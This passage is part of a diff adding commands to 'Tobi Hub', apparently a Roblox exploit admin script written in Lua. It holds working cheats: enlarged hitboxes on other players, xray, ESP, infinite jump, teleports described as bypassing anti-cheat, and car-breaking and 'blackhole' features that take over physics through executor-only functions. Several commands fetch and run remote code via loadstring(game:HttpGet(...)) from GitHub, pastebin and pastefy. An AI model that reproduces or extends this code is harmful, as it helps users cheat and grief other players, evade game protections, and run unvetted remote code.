+ A1.Parent = PlayerCharacter:FindFirstChild("Right Arm")
+ end
+ end)
+ wait(0.2)
+	 -- made by joshclark756#7155
+ local mouse = game.Players.LocalPlayer:GetMouse()
+ local uis = game:GetService("UserInputService")
+ 
+ -- Connect
+ mouse.Button1Down:Connect(function()
+	-- Check for Target & Left Shift
+	if mouse.Target and uis:IsKeyDown(Enum.KeyCode.LeftControl) then
+ local npc = mouse.target
+ local PlayerCharacter = game:GetService("Players").LocalPlayer.Character
+ local PlayerRootPart = PlayerCharacter.HumanoidRootPart
+ local A0 = Instance.new("Attachment")
+ local AP = Instance.new("AlignPosition")
+ local AO = Instance.new("AlignOrientation")
+ local A1 = Instance.new("Attachment")
+ for _, v in pairs(npc:GetDescendants()) do
+ if v:IsA("BasePart") and v.Name ~= "HumanoidRootPart" then
+ game:GetService("RunService").Stepped:Connect(function()
+ v.CanCollide = false
+ end)
+ end
+ end
+ 
+ for _, v in pairs(PlayerCharacter:GetDescendants()) do
+ if v:IsA("BasePart") then
+ if v.Name == "HumanoidRootPart" or v.Name == "UpperTorso" or v.Name == "Head" then
+ end
+ end
+ end
+ PlayerRootPart.Position = PlayerRootPart.Position+Vector3.new(0, 0, 0)
+ A0.Parent = npc
+ AP.Parent = npc
+ AO.Parent = npc
+ AP.Responsiveness = 200
+ AP.MaxForce = math.huge
+ AO.MaxTorque = math.huge
+ AO.Responsiveness = 200
+ AP.Attachment0 = A0
+ AP.Attachment1 = A1
+ AO.Attachment1 =  A1
+ AO.Attachment0 = A0
+ A1.Parent = PlayerCharacter.RightHand
+ end
+ end)
+ end)
+ 
+ local hiddenGUIS = {}
+ cmd.add({"hideguis"}, {"hideguis", "Hides guis"}, function()
+ function FindInTable(tbl,val)
+	 if tbl == nil then return false end
+	 for _,v in pairs(tbl) do
+		 if v == val then return true end
+	 end 
+	 return false
+ end
+ 
+	 for i,v in pairs(game.Players.LocalPlayer:FindFirstChildWhichIsA("PlayerGui"):GetDescendants()) do
+		 if (v:IsA("Frame") or v:IsA("ImageLabel") or v:IsA("ScrollingFrame")) and v.Visible then
+			 v.Visible = false
+			 if not FindInTable(hiddenGUIS,v) then
+				 table.insert(hiddenGUIS,v)
+			 end
+		 end
+	 end
+ end)
+ 
+ cmd.add({"showguis"}, {"showguis", "Show guis that were hidden using hideguis"}, function()
+	 for i,v in pairs(hiddenGUIS) do
+		 v.Visible = true
+	 end
+	 hiddenGUIS = {}
+ end)
+ 
+ cmd.add({"spin"}, {"spin {amount}", "Makes your character spin as fast as you want"}, function(...)
+	 
+	 
+	 
+	 wait();
+	 
+	 Notify({
+	 Description = "Spinning...";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+ });
+	 function getRoot(char)
+		 local rootPart = char:FindFirstChild('HumanoidRootPart') or char:FindFirstChild('Torso') or char:FindFirstChild('UpperTorso')
+		 return rootPart
+	 end
+	 
+	 local spinSpeed = (...)
+		 for i,v in pairs(getRoot(game.Players.LocalPlayer.Character):GetChildren()) do
+			 if v.Name == "Spinning" then
+				 v:Destroy()
+			 end
+		 end
+		 local Spin = Instance.new("BodyAngularVelocity")
+		 Spin.Name = "Spinning"
+		 Spin.Parent = getRoot(game.Players.LocalPlayer.Character)
+		 Spin.MaxTorque = Vector3.new(0, math.huge, 0)
+		 Spin.AngularVelocity = Vector3.new(0,spinSpeed,0)
+ end)
+ 
+ cmd.add({"unspin"}, {"unspin", "Makes your character unspin"}, function()
+	 
+ 
+ 
+ wait();
+ 
+ Notify({
+ Description = "Spin disabled";
+ Title = "Tobi Hub";
+ Duration = 5;
+ 
+ });
+	 function getRoot(char)
+		 local rootPart = char:FindFirstChild('HumanoidRootPart') or char:FindFirstChild('Torso') or char:FindFirstChild('UpperTorso')
+		 return rootPart
+	 end
+	 
+	 for i,v in pairs(getRoot(game.Players.LocalPlayer.Character):GetChildren()) do
+			 if v.Name == "Spinning" then
+				 v:Destroy()
+			 end
+		 end
+ end)
+ 
+ cmd.add({"notepad"}, {"notepad", "notepad for making scripts / etc"}, function()
+ loadstring(game:HttpGet("https://raw.githubusercontent.com/FilteringEnabled/NamelessAdmin/main/Notepad"))()
+ end)
+ 
+ cmd.add({"rc7"}, {"rc7", "RC7 Internal UI"}, function()
+ loadstring(game:HttpGet("https://raw.githubusercontent.com/FilteringEnabled/FE/main/rc7"))()
+ end)
+ 
+ cmd.add({"scriptviewer", "viewscripts"}, {"scriptviewer (viewscripts)", "Can view scripts made by 0866"}, function()
+	 loadstring(game:HttpGet("https://pastebin.com/raw/dva01xpE", true))()
+ end)
+ 
+ cmd.add({"hidename", "hname"}, {"hidename", "Hides your name only works on billboard uis"}, function()
+ for _,item in pairs(workspace[game.Players.LocalPlayer.Name].Head:GetChildren()) do
+		 if item:IsA('BillboardGui') then
+		 item:Remove()
+		 end
+ end
+	 wait(0.2)
+	 
+	 
+	 
+	 wait();
+	 
+	 Notify({
+	 Description = "Name has been hidden, this only works on billboard guis / custom name fonts";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+ });
+ end)
+ 
+ cmd.add({"hydroxide"}, {"hydroxide", "executes hydroxide"}, function()
+	 local owner = "Upbolt"
+ local branch = "revision"
+ 
+ local function webImport(file)
+	 return loadstring(game:HttpGetAsync(("https://raw.githubusercontent.com/%s/Hydroxide/%s/%s.lua"):format(owner, branch, file)), file .. '.lua')()
+ end
+ 
+ webImport("init")
+ webImport("ui/main")
+ end)
+ 
+ cmd.add({"remotespy", "simplespy"}, {"remotespy (simplespy)", "executes simplespy v3"}, function()
+ loadstring(game:HttpGet("https://github.com/exxtremestuffs/SimpleSpySource/raw/master/SimpleSpy.lua"))()
+ end)
+ 
+ cmd.add({"gravity", "grav"}, {"gravity <amount> (grav)", "sets game gravity to whatever u want"}, function(...)
+ game.Workspace.Gravity = (...)
+ end)
+ 
+ cmd.add({"uanograv", "unanchorednograv", "unanchorednogravity"}, {"uanograv (unanchorednograv)", "Makes unanchored parts have 0 gravity"}, function()
+	 wait();
+	 
+	 Notify({
+	 Description = "Made unanchored parts have no gravity";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+ });
+ spawn(function()
+	 while true do
+		 game.Players.LocalPlayer.MaximumSimulationRadius = math.pow(math.huge,math.huge)*math.huge
+		 game.Players.LocalPlayer.SimulationRadius = math.pow(math.huge,math.huge)*math.huge
+		 game:GetService("RunService").Stepped:wait()
+	 end
+ end)
+ local function zeroGrav(part)
+	 if part:FindFirstChild("BodyForce") then return end
+	 local temp = Instance.new("BodyForce")
+	 temp.Force = part:GetMass() * Vector3.new(0,workspace.Gravity,0)
+	 temp.Parent = part
+ end
+ 
+ for i,v in ipairs(workspace:GetDescendants()) do
+	 if v:IsA("Part") and v.Anchored == false then
+		 if not (v:IsDescendantOf(game.Players.LocalPlayer.Character)) then
+			 zeroGrav(v)
+		 end
+	 end
+ end
+ 
+ workspace.DescendantAdded:Connect(function(part)
+	 if part:IsA("Part") and part.Anchored == false then
+		 if not (part:IsDescendantOf(game.Players.LocalPlayer.Character)) then
+			 zeroGrav(part)
+		 end
+	 end
+ end)
+ end)
+ 
+ cmd.add({"funfact"}, {"funfact", "Says a random fun fact"}, function()
+ local GetURL = game:HttpGet("https://uselessfacts.jsph.pl/random.json?language=en")
+	 local HTTP = game:GetService("HttpService"):JSONDecode(GetURL)
+	 game:GetService("ReplicatedStorage").DefaultChatSystemChatEvents.SayMessageRequest:FireServer(HTTP.text,"All")
+ end)
+ 
+ cmd.add({"fireclickdetectors", "fcd"}, {"fireclickdetectors (fcd)", "Fires every click detector that's in workspace"}, function()
+ local ccamount = 0
+ 
+	 for i,v in pairs(game:GetDescendants()) do
+		 if v:IsA("ClickDetector") then
+				ccamount = ccamount + 1
+			 fireclickdetector(v)
+		 end
+	 end
+ 
+		 
+ 
+ 
+ wait();
+ 
+ Notify({
+ Description = "Fired " .. ccamount .. " amount of click detectors";
+ Title = "Tobi Hub";
+ Duration = 7;
+ 
+ });
+ end)
+ 
+ cmd.add({"tweengotocampos", "tweentocampos", "tweentcp"}, {"tweengotocampos (tweentcp)", "Another version of goto camera position but bypassing more anti-cheats"}, function(...)
+ local player = game.Players.LocalPlayer
+ local UserInputService = game:GetService("UserInputService")
+ local TweenService = game:GetService("TweenService")
+ 
+ -- function to teleport the player to the camera's position using tweening
+ local function teleportPlayer()
+	 local character = player.Character or player.CharacterAdded:wait(1)
+	 local camera = game.Workspace.CurrentCamera
+	 local cameraPosition = camera.CFrame.Position
+	 
+	 -- create a new tween that moves the player's primary part to the camera position
+	 local tween = TweenService:Create(character.PrimaryPart, TweenInfo.new(2), {
+		 CFrame = CFrame.new(cameraPosition)
+	 })
+	 
+	 tween:Play()
+ end
+ 
+ 
+		 local camera = game.Workspace.CurrentCamera
+		 repeat wait() until camera.CFrame ~= CFrame.new()
+ 
+		 teleportPlayer()
+   
+ end)
+ 
+ cmd.add({"gotopart", "topart"}, {"gotopart {partname} (topart)", "Makes you teleport to a part you want"}, function(...)
+	 local parts = game.Workspace:GetChildren()
+	 local targetParts = {}
+	 for i, child in pairs(parts) do
+	 if child.Name == (...) then
+	 table.insert(targetParts, child)
+	 end
+	 end
+	 
+	 local index = 1
+	 game:GetService("RunService").Stepped:Connect(function()
+	 if targetParts[index] then
+	 game.Players.LocalPlayer.Character:MoveTo(targetParts[index].Position)
+	 index = index + 1
+	 wait(0.4)
+	 end
+	 end)
+ end)
+ 
+ 
+ cmd.add({"swim"}, {"swim {speed}", "Swim in the air"}, function(...)
+ speaker = game.Players.LocalPlayer
+ game.Workspace.Gravity = 0
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Climbing,false)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.FallingDown,false)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Flying,false)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Freefall,false)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.GettingUp,false)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Jumping,false)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Landed,false)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Physics,false)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.PlatformStanding,false)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Ragdoll,false)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Running,false)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.RunningNoPhysics,false)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Seated,false)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.StrafingNoPhysics,false)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Swimming,false)
+	 speaker.Character.Humanoid:ChangeState(Enum.HumanoidStateType.Swimming)
+	 game.Players.LocalPlayer.Character.Humanoid.WalkSpeed = (...)
+	 if (...) == nil then
+			 game.Players.LocalPlayer.Character.Humanoid.WalkSpeed = 16
+			 end
+ end)
+ 
+ cmd.add({"unswim"}, {"unswim", "Stops the swim script"}, function(...)
+ speaker = game.Players.LocalPlayer
+ game.Workspace.Gravity = 168
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Climbing,true)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.FallingDown,true)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Flying,true)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Freefall,true)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.GettingUp,true)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Jumping,true)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Landed,true)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Physics,true)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.PlatformStanding,true)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Ragdoll,true)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Running,true)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.RunningNoPhysics,true)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Seated,true)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.StrafingNoPhysics,true)
+	 speaker.Character.Humanoid:SetStateEnabled(Enum.HumanoidStateType.Swimming,true)
+	 speaker.Character.Humanoid:ChangeState(Enum.HumanoidStateType.RunningNoPhysics)
+	 game.Players.LocalPlayer.Character.Humanoid.WalkSpeed = 16
+ end)
+ 
+ cmd.add({"esppart", "partesp"}, {"esppart {partname} (partesp)", "Makes you be able to see any part"}, function(...)
+	 local parts = game.Workspace:GetChildren()
+	 local targetParts = {}
+	 for i, child in pairs(parts) do
+	 if child.Name == (...) then
+	 table.insert(targetParts, child)
+	 end
+	 end
+	 
+	 for i, part in ipairs(targetParts) do
+	 -- Create a new BoxHandleAdornment
+	 local adornment = Instance.new("BoxHandleAdornment")
+	 adornment.Adornee = part
+	 adornment.ZIndex = 5
+	 adornment.AlwaysOnTop = true
+	 adornment.Transparency = 0.5
+	 adornment.Color3 = Color3.new(1, 0, 0)
+	 
+	 adornment.Parent = part.Parent
+	 end
+ end)
+ 
+ cmd.add({"unesppart", "unpartesp"}, {"unesppart (unpartesp)", "Removes the esp from the parts"}, function(...)
+	 local parts = game.Workspace:GetChildren()
+ 
+	 for i, part in ipairs(parts) do
+	 if part:IsA("BoxHandleAdornment") then
+	 part:Destroy()
+	 end
+	 end
+ end)
+ 
+ cmd.add({"viewpart", "viewp"}, {"viewpart {partname} (vpart)", "Views a part"}, function(...)
+	 local parts = game.Workspace:GetChildren()
+	 local partList = {}
+	 for i, child in pairs(parts) do
+		 if child.Name == (...) then
+			 table.insert(partList, child)
+		 end
+	 end
+	 
+	 local camera = game.Workspace.CurrentCamera
+	 camera.CameraType = "Scriptable"
+	 
+	 local index = 1
+	 while true do
+		 camera.CoordinateFrame = partList[index].CFrame
+		 index = index + 1
+		 if index > #partList then
+			 index = 1
+		 end
+		 wait(0.7)
+	 end
+ end)
+ 
+ cmd.add({"unviewpart", "unviewp"}, {"unviewpart (unviewp)", "Unviews the part"}, function()
+	 local camera = game.Workspace.CurrentCamera
+	 camera.CameraType = "Custom"	
+	 wait(0.2)
+	 local workspace = game.Workspace
+ Players = game:GetService("Players")
+ local speaker = Players.LocalPlayer
+ workspace.CurrentCamera:remove()
+	 wait(.1)
+	 workspace.CurrentCamera.CameraSubject = speaker.Character:FindFirstChildWhichIsA('Humanoid')
+	 workspace.CurrentCamera.CameraType = "Custom"
+	 speaker.CameraMinZoomDistance = 0.5
+	 speaker.CameraMaxZoomDistance = 400
+	 speaker.CameraMode = "Classic"
+	 speaker.Character.Head.Anchored = false
+ end)
+ 
+ cmd.add({"console"}, {"console", "Opens developer console"}, function()
+	game.StarterGui:SetCore("DevConsoleVisible", true)
+ end)
+
+ loophitbox = false
+ cmd.add({"hitbox", "hbox"}, {"hitbox {amount}", "Makes everyones hitbox as much as you want"}, function(h, d)
+	 
+	if loophitbox == true then
+loophitbox = false
+	end
+ Username = h
+ Plr = getPlr(h)
+ 
+ wait();
+ 
+ Notify({
+ Description = "Hitbox changed";
+ Title = "Tobi Hub";
+ Duration = 5;
+ 
+ });
+	 _G.HeadSize = d
+	 _G.Disabled = true
+
+	 if _G.HeadSize == nil then
+_G.HeadSize = 10
+	 end
+	 
+	 loophitbox = true
+ 
+	 if Username == "all" or Username == "others" then
+			game:GetService("RunService").Stepped:Connect(function()
+				if loophitbox then
+		 for i,v in next, game:GetService('Players'):GetPlayers() do
+		 if v.Name ~= game:GetService('Players').LocalPlayer.Name then
+		 v.Character.HumanoidRootPart.Size = Vector3.new(_G.HeadSize,_G.HeadSize,_G.HeadSize)
+		 v.Character.HumanoidRootPart.Transparency = 0.9
+		 v.Character.HumanoidRootPart.BrickColor = BrickColor.new("Really black")
+		 v.Character.HumanoidRootPart.Material = "Neon"
+		 v.Character.HumanoidRootPart.CanCollide = false
+		 end
+		end
+	end
+end)
+ else
+			game:GetService("RunService").Stepped:Connect(function()
+								if loophitbox then
+		 Plr.Character.HumanoidRootPart.Size = Vector3.new(_G.HeadSize,_G.HeadSize,_G.HeadSize)
+		 Plr.Character.HumanoidRootPart.Transparency = 0.7
+		 Plr.Character.HumanoidRootPart.BrickColor = BrickColor.new("Really black")
+		 Plr.Character.HumanoidRootPart.Material = "Neon"
+		 Plr.Character.HumanoidRootPart.CanCollide = false
+
+end
+end)
+ end
+ end)
+ 
+ 
+ cmd.add({"unhitbox", "unhbox"}, {"unhitbox", "Disables hitbox"}, function(h)
+	 Username = h
+	 Plr = getPlr(h)
+ 
+		 _G.HeadSize = 5
+		 _G.Disabled = false
+		 
+		 loophitbox = false
+	 
+		 if Username == "all" or Username == "others" then
+			 for i,v in next, game:GetService('Players'):GetPlayers() do
+			 if v.Name ~= game:GetService('Players').LocalPlayer.Name then
+			 v.Character.HumanoidRootPart.Size = Vector3.new(_G.HeadSize,_G.HeadSize,_G.HeadSize)
+			 v.Character.HumanoidRootPart.Transparency = 1
+			 v.Character.HumanoidRootPart.BrickColor = BrickColor.new("Really black")
+			 v.Character.HumanoidRootPart.Material = "Neon"
+			 v.Character.HumanoidRootPart.CanCollide = false
+			 end
+	 end
+	 else
+			 Plr.Character.HumanoidRootPart.Size = Vector3.new(_G.HeadSize,_G.HeadSize,_G.HeadSize)
+			 Plr.Character.HumanoidRootPart.Transparency = 1
+			 Plr.Character.HumanoidRootPart.BrickColor = BrickColor.new("Really black")
+			 Plr.Character.HumanoidRootPart.Material = "Neon"
+			 Plr.Character.HumanoidRootPart.CanCollide = false
+	 end
+ end)
+ 
+ cmd.add({"breakcars", "bcars"}, {"breakcars (bcars)", "Breaks any car"}, function()
+	 
+ 
+ 
+ wait();
+ 
+ Notify({
+ Description = "Car breaker loaded, sit on a vehicle need to be the driver";
+ Title = "Tobi Hub";
+ Duration = 5;
+ 
+ });
+	 local UserInputService = game:GetService("UserInputService")
+ local Mouse = game:GetService("Players").LocalPlayer:GetMouse()
+ local Folder = Instance.new("Folder", game:GetService("Workspace"))
+ local Part = Instance.new("Part", Folder)
+ local Attachment1 = Instance.new("Attachment", Part)
+ Part.Anchored = true
+ Part.CanCollide = false
+ Part.Transparency = 1
+ local Updated = Mouse.Hit + Vector3.new(0, 5, 0)
+ local NetworkAccess = coroutine.create(function()
+	 settings().Physics.AllowSleep = false
+	 while game:GetService("RunService").RenderStepped:Wait() do
+		 for _, Players in next, game:GetService("Players"):GetPlayers() do
+			 if Players ~= game:GetService("Players").LocalPlayer then
+				 Players.MaximumSimulationRadius = 0 
+				 sethiddenproperty(Players, "SimulationRadius", 0) 
+			 end 
+		 end
+		 game:GetService("Players").LocalPlayer.MaximumSimulationRadius = math.pow(math.huge,math.huge)
+		 setsimulationradius(math.huge) 
+	 end 
+ end) 
+ coroutine.resume(NetworkAccess)
+ local function ForcePart(v)
+	 if v:IsA("Part") and v.Anchored == false and v.Parent:FindFirstChild("Humanoid") == nil and v.Parent:FindFirstChild("Head") == nil and v.Name ~= "Handle" then
+		 Mouse.TargetFilter = v
+		 for _, x in next, v:GetChildren() do
+			 if x:IsA("BodyAngularVelocity") or x:IsA("BodyForce") or x:IsA("BodyGyro") or x:IsA("BodyPosition") or x:IsA("BodyThrust") or x:IsA("BodyVelocity") or x:IsA("RocketPropulsion") then
+				 x:Destroy()
+			 end
+		 end
+		 if v:FindFirstChild("Attachment") then
+			 v:FindFirstChild("Attachment"):Destroy()
+		 end
+		 if v:FindFirstChild("AlignPosition") then
+			 v:FindFirstChild("AlignPosition"):Destroy()
+		 end
+		 if v:FindFirstChild("Torque") then
+			 v:FindFirstChild("Torque"):Destroy()
+		 end
+		 v.CanCollide = false
+		 local Torque = Instance.new("Torque", v)
+		 Torque.Torque = Vector3.new(100000, 100000, 100000)
+		 local AlignPosition = Instance.new("AlignPosition", v)
+		 local Attachment2 = Instance.new("Attachment", v)
+		 Torque.Attachment0 = Attachment2
+		 AlignPosition.MaxForce = 9999999999999999
+		 AlignPosition.MaxVelocity = math.huge
+		 AlignPosition.Responsiveness = 200
+		 AlignPosition.Attachment0 = Attachment2 
+		 AlignPosition.Attachment1 = Attachment1
+	 end
+ end
+ for _, v in next, game:GetService("Workspace"):GetDescendants() do
+	 ForcePart(v)
+ end
+ game:GetService("Workspace").DescendantAdded:Connect(function(v)
+	 ForcePart(v)
+ end)
+ UserInputService.InputBegan:Connect(function(Key, Chat)
+	 if Key.KeyCode == Enum.KeyCode.E and not Chat then
+		Updated = Mouse.Hit + Vector3.new(0, 5, 0)
+	 end
+ end)
+ spawn(function()
+	 while game:GetService("RunService").RenderStepped:Wait() do
+		 Attachment1.WorldCFrame = Updated
+	 end
+ end)
+ end)
+ 
+ cmd.add({"firetouchinterests", "fti"}, {"firetouchinterests (fti)", "Fires every Touch Interest that's in workspace"}, function()
+ local ftiamount = 0
+ 
+		 for _,v in pairs(workspace:GetDescendants()) do
+		 if v:IsA("TouchTransmitter") then
+							ftiamount = ftiamount + 1
+		 firetouchinterest(game.Players.LocalPlayer.Character.HumanoidRootPart, v.Parent, 0) --0 is touch
+		 wait()
+		 firetouchinterest(game.Players.LocalPlayer.Character.HumanoidRootPart, v.Parent, 1) -- 1 is untouch
+		 end
+		 end
+ 
+		 
+ 
+ 
+ wait();
+ 
+ Notify({
+ Description = "Fired " .. ftiamount .. " amount of touch interests";
+ Title = "Tobi Hub";
+ Duration = 7;
+ 
+ });
+ end)
+ 
+ cmd.add({"infjump", "infinitejump"}, {"infjump (infinitejump)", "Makes you be able to jump infinitly"}, function()
+	 
+	 
+	 
+	 wait();
+	 
+	 Notify({
+	 Description = "Infinite jump enabled";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+ });
+	 _G.infinjump = true
+ 
+ local Player = game:GetService("Players").LocalPlayer
+ local Mouse = Player:GetMouse()
+ Mouse.KeyDown:connect(function(k)
+ if _G.infinjump then
+ if k:byte() == 32 then
+ Humanoid = game:GetService("Players").LocalPlayer.Character:FindFirstChildOfClass("Humanoid")
+ Humanoid:ChangeState("Jumping")
+ wait(0.1)
+ Humanoid:ChangeState("Seated")
+ end
+ end
+ end)
+ end)
+ 
+ cmd.add({"uninfjump", "uninfinitejump"}, {"uninfjump (uninfinitejump)", "Makes you NOT be able to infinitly jump"}, function()
+	 
+ 
+ 
+ wait();
+ 
+ Notify({
+ Description = "Infinite jump disabled";
+ Title = "Tobi Hub";
+ Duration = 5;
+ 
+ });
+	 _G.infinjump = false
+ 
+ local Player = game:GetService("Players").LocalPlayer
+ local Mouse = Player:GetMouse()
+ Mouse.KeyDown:connect(function(k)
+ if _G.infinjump then
+ if k:byte() == 32 then
+ Humanoid = game:GetService("Players").LocalPlayer.Character:FindFirstChildOfClass("Humanoid")
+ Humanoid:ChangeState("Jumping")
+ wait(0.1)
+ Humanoid:ChangeState("Seated")
+ end
+ end
+ end)
+ end)
+ 
+ cmd.add({"xray", "xrayon"}, {"xray (xrayon)", "Makes you be able to see through walls"}, function()
+	 
+	 
+	 
+	 wait();
+	 
+	 Notify({
+	 Description = "Xray enabled";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+ });
+ transparent = true
+	 x(transparent)
+ end)
+ 
+ cmd.add({"unxray", "xrayoff"}, {"unxray (xrayoff)", "Makes you not be able to see through walls"}, function()
+	 
+	 
+	 
+	 wait();
+	 
+	 Notify({
+	 Description = "Xray disabled";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+ });
+ transparent = false
+	 x(transparent)
+ end)
+ 
+ cmd.add({"pastebinscraper", "pastebinscrape"}, {"pastebinscraper (pastebinscrape)", "Scrapes paste bin posts"}, function()
+	 
+	 
+	 
+	 wait();
+	 
+	 Notify({
+	 Description = "Pastebin scraper loaded";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+ });
+	 loadstring(game:HttpGet("https://raw.githubusercontent.com/FilteringEnabled/FE/main/PastebinScraperScript"))()
+	 game:GetService("CoreGui").Scraper["Pastebin Scraper"].BackgroundTransparency = 0.5
+	 game:GetService("CoreGui").Scraper["Pastebin Scraper"].TextButton.Text = "             ⭐ Pastebin Post Scraper ⭐"
+	 game:GetService("CoreGui").Scraper["Pastebin Scraper"].Content.Search.PlaceholderText = "Search for a post here..."
+	 game:GetService("CoreGui").Scraper["Pastebin Scraper"].Content.Search.BackgroundTransparency = 0.4	
+ end)
+ 
+ cmd.add({"amongus", "amogus"}, {"amongus (amogus)", "among us in real life, sus sus."}, function()
+	 
+	 
+	 
+	 wait();
+	 
+	 Notify({
+	 Description = "Amog us...";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+ });
+	 loadstring(game:HttpGet(('https://pastefy.ga/aMY1wxRS/raw'),true))()
+ end)
+ 
+ cmd.add({"blackhole"}, {"blackhole", "Makes unanchored parts teleport to the black hole"}, function()
+	 local UserInputService = game:GetService("UserInputService")
+	 local Mouse = game:GetService("Players").LocalPlayer:GetMouse()
+	 local Folder = Instance.new("Folder", game:GetService("Workspace"))
+	 local Part = Instance.new("Part", Folder)
+	 local Attachment1 = Instance.new("Attachment", Part)
+	 Part.Anchored = true
+	 Part.CanCollide = false
+	 Part.Transparency = 1
+	 local Updated = Mouse.Hit + Vector3.new(0, 5, 0)
+	 local NetworkAccess = coroutine.create(function()
+		 settings().Physics.AllowSleep = false
+		 while game:GetService("RunService").RenderStepped:Wait() do
+			 for _, Players in next, game:GetService("Players"):GetPlayers() do
+				 if Players ~= game:GetService("Players").LocalPlayer then
+					 Players.MaximumSimulationRadius = 0 
+					 sethiddenproperty(Players, "SimulationRadius", 0) 
+				 end 
+			 end
+			 game:GetService("Players").LocalPlayer.MaximumSimulationRadius = math.pow(math.huge,math.huge)
+		 end 
+	 end) 
+	 coroutine.resume(NetworkAccess)
+	 local function ForcePart(v)
+		 if v:IsA("Part") and v.Anchored == false and v.Parent:FindFirstChild("Humanoid") == nil and v.Parent:FindFirstChild("Head") == nil and v.Name ~= "Handle" then
+			 Mouse.TargetFilter = v
+			 for _, x in next, v:GetChildren() do
+				 if x:IsA("BodyAngularVelocity") or x:IsA("BodyForce") or x:IsA("BodyGyro") or x:IsA("BodyPosition") or x:IsA("BodyThrust") or x:IsA("BodyVelocity") or x:IsA("RocketPropulsion") then
+					 x:Destroy()
+				 end
+			 end
+			 if v:FindFirstChild("Attachment") then
+				 v:FindFirstChild("Attachment"):Destroy()
+			 end
+			 if v:FindFirstChild("AlignPosition") then
+				 v:FindFirstChild("AlignPosition"):Destroy()
+			 end
+			 if v:FindFirstChild("Torque") then
+				 v:FindFirstChild("Torque"):Destroy()
+			 end
+			 v.CanCollide = false
+			 local Torque = Instance.new("Torque", v)
+			 Torque.Torque = Vector3.new(100000, 100000, 100000)
+			 local AlignPosition = Instance.new("AlignPosition", v)
+			 local Attachment2 = Instance.new("Attachment", v)
+			 Torque.Attachment0 = Attachment2
+			 AlignPosition.MaxForce = 9999999999999999
+			 AlignPosition.MaxVelocity = math.huge
+			 AlignPosition.Responsiveness = 200
+			 AlignPosition.Attachment0 = Attachment2 
+			 AlignPosition.Attachment1 = Attachment1
+		 end
+	 end
+	 for _, v in next, game:GetService("Workspace"):GetDescendants() do
+		 ForcePart(v)
+	 end
+	 game:GetService("Workspace").DescendantAdded:Connect(function(v)
+		 ForcePart(v)
+	 end)
+	 UserInputService.InputBegan:Connect(function(Key, Chat)
+		 if Key.KeyCode == Enum.KeyCode.E and not Chat then
+			Updated = Mouse.Hit + Vector3.new(0, 5, 0)
+		 end
+	 end)
+	 spawn(function()
+		 while game:GetService("RunService").RenderStepped:Wait() do
+			 Attachment1.WorldCFrame = Updated
+		 end
+	 end)
+	 
+	 
+	 
+	 wait();
+	 
+	 Notify({
+	 Description = "Blackhole has been loaded, press e to change the position to where your mouse is";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+ });
+ end)
+ 
+ cmd.add({"fullbright", "fullb"}, {"fullbright (fullb)", "Makes games that are really dark to have no darkness and be really light"}, function()
+	 if not _G.FullBrightExecuted then
+ 
+		 _G.FullBrightEnabled = false
+	 
+		 _G.NormalLightingSettings = {
+			 Brightness = game:GetService("Lighting").Brightness,
+			 ClockTime = game:GetService("Lighting").ClockTime,
+			 FogEnd = game:GetService("Lighting").FogEnd,
+			 GlobalShadows = game:GetService("Lighting").GlobalShadows,
+			 Ambient = game:GetService("Lighting").Ambient
+		 }
+	 
+		 game:GetService("Lighting"):GetPropertyChangedSignal("Brightness"):Connect(function()
+			 if game:GetService("Lighting").Brightness ~= 1 and game:GetService("Lighting").Brightness ~= _G.NormalLightingSettings.Brightness then
+				 _G.NormalLightingSettings.Brightness = game:GetService("Lighting").Brightness
+				 if not _G.FullBrightEnabled then
+					 repeat
+						 wait()
+					 until _G.FullBrightEnabled
+				 end
+				 game:GetService("Lighting").Brightness = 1
+			 end
+		 end)
+	 
+		 game:GetService("Lighting"):GetPropertyChangedSignal("ClockTime"):Connect(function()
+			 if game:GetService("Lighting").ClockTime ~= 12 and game:GetService("Lighting").ClockTime ~= _G.NormalLightingSettings.ClockTime then
+				 _G.NormalLightingSettings.ClockTime = game:GetService("Lighting").ClockTime
+				 if not _G.FullBrightEnabled then
+					 repeat
+						 wait()
